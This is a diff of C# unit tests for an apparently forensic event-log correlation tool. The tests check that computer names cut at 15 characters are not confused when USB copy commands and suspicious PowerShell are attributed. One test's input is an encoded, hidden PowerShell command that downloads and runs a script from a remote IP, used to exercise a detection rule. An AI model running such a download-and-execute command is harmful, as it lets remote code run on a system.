@@ -294,8 +294,10 @@ public sealed class TwoStationsMediaTests
         Assert.Equal((Severity.Medium, ""), (f.Severity, f.Host));
         Assert.Contains($"probele nu arată pe care calculator s-a dat comanda (numele „{Cut}” se potrivește cu mai multe calculatoare din caz)", f.Description);
         Assert.DoesNotContain(Serial, All(f));
-        var run = Assert.Single(Rules([.. StickOn(Long), From(other), Started(Cut, 5, @"E:\unealta.exe")]), x => x.RuleId == "EXEC-FROM-REMOVABLE");
+        var run = Assert.Single(Rules([.. StickOn(Long), From(other), E(Cut, "BAM", "", 5, path: @"E:\unealta.exe")]), x => x.RuleId == "EXEC-FROM-REMOVABLE");
         Assert.Contains("probele nu arată că este același calculator", run.PlainWhat);
+        // an event log does not cut the name: that program ran on a third computer, where E: was not the stick
+        Assert.DoesNotContain(Rules([.. StickOn(Long), From(other), Started(Cut, 5, @"E:\unealta.exe")]), x => x.RuleId == "EXEC-FROM-REMOVABLE");
         // a record of the same command with the whole name says on which one it was
         var known = Assert.Single(Copies([.. StickOn(Long), From(other), Typed(Cut, 5, command), Typed(Long, 5, command)]));
         Assert.Equal(Severity.High, known.Severity);
@@ -304,6 +306,127 @@ public sealed class TwoStationsMediaTests
         // written whole by both sources, each command is of its own computer
         var both = Copies([.. StickOn(Long), From(other), Typed(Long, 5, command), Typed(other, 5, command)]);
         Assert.Equal([(Severity.High, Long, true), (Severity.Info, other, false)], both.Select(x => (x.Severity, x.Host, All(x).Contains(Serial, StringComparison.Ordinal))).OrderByDescending(x => x.Severity));
+    }
+
+    // ---- two computers whose names differ only after the 15th character (review R21B, 3) ----
+
+    private const string First = "PC-SECRETARIAT1", Tenth = "PC-SECRETARIAT10";
+
+    [Fact]
+    public void Two_computers_whose_event_logs_write_a_short_name_and_a_longer_one_are_two()
+    {
+        const string both = $"{First}, {Tenth}";
+        Assert.Equal(both, Computers(From(First), From(Tenth)));
+        // the System log of one and the Security log of the other; a name written with other letters
+        Assert.Equal(both, Computers(From(First), Started(Tenth, 5, @"C:\x.exe")));
+        Assert.Equal(both, Computers(Started(First, 5, @"C:\x.exe"), From(Tenth), From(First.ToLowerInvariant()), Typed(Tenth, 6, "dir")));
+        // what may have the name cut does not make them one, nor a third computer
+        Assert.Equal(both, Computers(Typed(First, 4, "dir"), From(First), From(Tenth), Typed(First, 5, "dir")));
+        Assert.Equal($"{both}, PC-SECRETARIAT11", Computers(From(First), From(Tenth), From("PC-SECRETARIAT11")));
+        // with a domain, for both or for one of them; the short one joined to the domain later
+        Assert.Equal($"{First}.lab.local, {Tenth}.lab.local", Computers(From(First + ".lab.local"), From(Tenth + ".lab.local"), Typed(First, 5, "dir")));
+        Assert.Equal($"{Tenth}.lab.local, {First}", Computers(From(First), From(Tenth + ".lab.local")));
+        Assert.Equal($"{First}.lab.local, {Tenth}.lab.local", Computers(From(First), From(First + ".lab.local"), From(Tenth + ".lab.local")));
+        // a third log names first one, then the other: each has its own log of that channel
+        Assert.Equal(both, Computers(Numbered("EV-1", First, 7, -900), Numbered("EV-1", Tenth, 8, -800), Numbered("EV-2", First, 70, -950), Numbered("EV-3", Tenth, 70, -700)));
+        // the longer name was the short one, which another computer has now: with or without a domain
+        TimelineEvent change = Numbered("EV-1", Tenth, 90, -8000, "6011", ("Data0", First), ("Data1", Tenth));
+        Assert.Equal(both, Computers(change, From(First)));
+        Assert.Equal($"{First}.lab.local, {Tenth}", Computers(change, From(First + ".lab.local")));
+    }
+
+    [Theory]
+    [InlineData(First, Tenth)]
+    [InlineData(Tenth, First)]
+    [InlineData(First, Tenth + ".lab.local")]
+    public void A_copy_command_on_one_of_two_computers_with_nearly_the_same_name_does_not_name_the_stick_of_the_other(string command, string stick)
+    {
+        TimelineEvent Asked(string host) => E(host, "EventLog:Microsoft-Windows-PowerShell/Operational", "4104", 5, "ana.pop", fields: ("ScriptBlockText", @"copy C:\Date\plan.docx E:\"));
+        TimelineEvent[] logs = [.. StickOn(stick), From(stick), From(command)];
+        var f = Assert.Single(Copies([.. logs, Asked(command)]));
+        Assert.Equal((Severity.Info, command), (f.Severity, f.Host));
+        Assert.DoesNotContain(Serial, All(f));
+        Assert.Contains($"probele nu arată ce era unitatea E: pe calculatorul {command} (", f.Description);
+        // on its own computer the stick is named, as before
+        var own = Assert.Single(Copies([.. logs, Asked(stick)]));
+        Assert.Equal((Severity.High, stick), (own.Severity, own.Host));
+        Assert.Contains(Serial, own.Description);
+    }
+
+    [Fact]
+    public void A_transcript_with_the_short_name_is_of_neither_of_the_two_and_the_finding_says_why()
+    {
+        const string copy = @"copy C:\Date\plan.docx E:\", why = $"(numele „{First}” se potrivește cu mai multe calculatoare din caz)";
+        TimelineEvent[] logs = [.. StickOn(Tenth), From(First), From(Tenth)];
+        var f = Assert.Single(Copies([.. logs, Typed(First, 5, copy)]));
+        Assert.Equal((Severity.Medium, ""), (f.Severity, f.Host));
+        Assert.Contains("probele nu arată pe care calculator s-a dat comanda " + why, f.Description);
+        Assert.DoesNotContain(Serial, All(f));
+        // a drive that no medium of the case had: the computer is not said either
+        var unknown = Assert.Single(Copies([.. logs, Typed(First, 5, @"copy C:\Date\plan.docx G:\")]));
+        Assert.Contains($"probele nu arată ce era unitatea G: (suport amovibil, alt disc sau folder din rețea) și nici pe care calculator s-a dat comanda {why}", unknown.Description);
+        Assert.Equal("", unknown.Host);
+        // the longer name is always whole
+        var known = Assert.Single(Copies([.. logs, Typed(Tenth, 5, copy)]));
+        Assert.Equal((Severity.High, Tenth), (known.Severity, known.Host));
+    }
+
+    [Fact]
+    public void A_finding_that_took_the_short_name_from_a_transcript_does_not_accuse_the_computer_with_that_name()
+    {
+        string encoded = "powershell.exe -nop -w hidden -e " + Convert.ToBase64String(System.Text.Encoding.Unicode.GetBytes("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a')"));
+        Finding Suspicious(params TimelineEvent[] more) => Assert.Single(Correlation.Run([.. more, Typed(First, 5, encoded)]), x => x.RuleId == "PS-TRANSCRIPT-SUSPICIOUS");
+        var f = Suspicious(From(First), From(Tenth));
+        Assert.Equal("", f.Host);
+        Assert.Contains($"Stație neprecizată: numele „{First}” din probe se potrivește cu mai multe calculatoare din caz.", f.Limitations);
+        // where only one of the two is in the case, as before
+        foreach (var one in new[] { First, Tenth }) Assert.Equal(First, Suspicious(From(one)).Host);
+        Assert.Equal(First, Suspicious(From(First), From(B)).Host);
+    }
+
+    [Theory]
+    [InlineData("the event of the change")]
+    [InlineData("the numbers of the records")]
+    public void One_computer_renamed_from_the_short_name_to_the_longer_one_or_back_stays_one(string shownBy)
+    {
+        List<(string Before, string After)> changes = [(First, Tenth), (Tenth, First), (First, Tenth + ".lab.local")];
+        // with a domain in both names, a cut one written after the change can be of either: only the event tells, as for any other two long names
+        if (shownBy == "the event of the change") changes.Add((First + ".lab.local", Tenth + ".lab.local"));
+        else Assert.Equal(Tenth + ".lab.local", Computers(Numbered("EV-SYS", First + ".lab.local", 7, -9000), Numbered("EV-SYS", Tenth + ".lab.local", 8, -8000)));
+        foreach (var (before, after) in changes)
+        {
+            TimelineEvent[] old = shownBy == "the event of the change"
+                ? [Numbered("EV-SYS", before, 7, -9000), Numbered("EV-SYS", after, 90, -8000, "6011", ("Data0", before.Split('.')[0]), ("Data1", after.Split('.')[0]))]
+                : [Numbered("EV-SYS", before, 7, -9000), Numbered("EV-SYS", after, 8, -8000)];
+            Assert.Equal(after, Computers(old));
+            // its transcripts have the short name, before the change and after it
+            foreach (bool with1006 in new[] { true, false })
+                Assert.Equal(Day(after, after, with1006), Day(after, First, with1006, [.. old, Typed(First, -8500, "dir")]));
+        }
+    }
+
+    [Fact]
+    public void The_event_of_a_change_that_may_have_the_name_cut_is_of_the_computer_that_wrote_it()
+    {
+        TimelineEvent Change(string recordOf) => Numbered("EV-1", recordOf, 90, -8000, "6011", ("Data0", "PC-VECHI"), ("Data1", First));
+        TimelineEvent old = Numbered("EV-1", "PC-VECHI", 7, -9000);
+        string OfOld(string recordOf) => new RecordStations([old, Change(recordOf), From(First), From(Tenth)]).Name("PC-VECHI");
+        Assert.Equal(Tenth, OfOld(Tenth));
+        Assert.Equal(First, OfOld(First));
+        Assert.Equal("PC-VECHI", OfOld("PC-VECHI"));   // not known which of the two: it stays apart
+    }
+
+    [Theory]
+    [InlineData(Tenth)]
+    [InlineData(Tenth + ".lab.local")]
+    public void One_computer_of_sixteen_characters_whole_in_its_logs_and_cut_in_a_transcript_stays_one(string whole)
+    {
+        foreach (bool with1006 in new[] { true, false })
+        {
+            var one = Day(whole, whole, with1006);
+            Assert.Contains(one, f => f.StartsWith($"MEDIA-COPY-COMMAND High/High „” {Serial} ", StringComparison.Ordinal));
+            Assert.Equal(one, Day(whole, First, with1006));
+        }
     }
 
     [Fact]
